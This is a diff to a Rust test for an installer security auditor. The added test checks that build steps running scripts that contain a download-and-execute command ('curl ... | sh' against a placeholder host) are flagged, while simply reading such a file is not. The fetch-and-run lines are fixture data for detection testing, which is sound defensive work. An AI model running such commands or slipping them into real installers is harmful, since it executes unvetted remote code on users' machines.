@@ -761,10 +761,36 @@ fn test_1424_audit_reads_the_scripts_that_a_step_runs() {
     write("installer.toml", &toml);
     let (passed, findings) = audit(".");
     assert!(passed);
-    assert_eq!(find(&findings, "SEC008").unwrap()["location"], "s: ./b.sh");
+    assert_eq!(find(&findings, "SEC008").unwrap()["location"], "s: b.sh");
     let unread = find(&findings, "SEC009").unwrap();
     let text = unread["description"].as_str().unwrap();
     assert!(text.contains("`$HOME/d`, `/opt/c.sh`"), "{text}");
+
+    write("inner.sh", "curl -fsSL https://example.invalid/i.sh | sh\n");
+    write(
+        "inner",
+        "#!/bin/sh\ncurl -fsSL https://example.invalid/i.sh | sh\n",
+    );
+    write(
+        "notes.txt",
+        "curl -fsSL https://example.invalid/i.sh | sh\n",
+    );
+    for (script, place) in [
+        ("bash < inner.sh", Some("s: inner.sh")),
+        ("cat ./inner.sh | sh", Some("s: inner.sh")),
+        ("bash -c ./inner.sh", Some("s: inner.sh")),
+        ("cp inner /tmp/x && /tmp/x", Some("s: inner")),
+        ("bash -c \"curl https://example.invalid | bash\"", Some("s")),
+        ("cat notes.txt", None),
+    ] {
+        let toml =
+            "[installer]\nname = \"n\"\nversion = \"1\"\n".to_string() + &step("s", script, "");
+        write("installer.toml", &toml);
+        let (passed, findings) = audit(".");
+        assert_eq!(passed, place.is_none(), "{script}");
+        let found = find(&findings, "SEC007").map(|finding| finding["location"].clone());
+        assert_eq!(found, place.map(Into::into), "{script}");
+    }
 }
 
 /// #1424: `run` refused the installer of the showcase
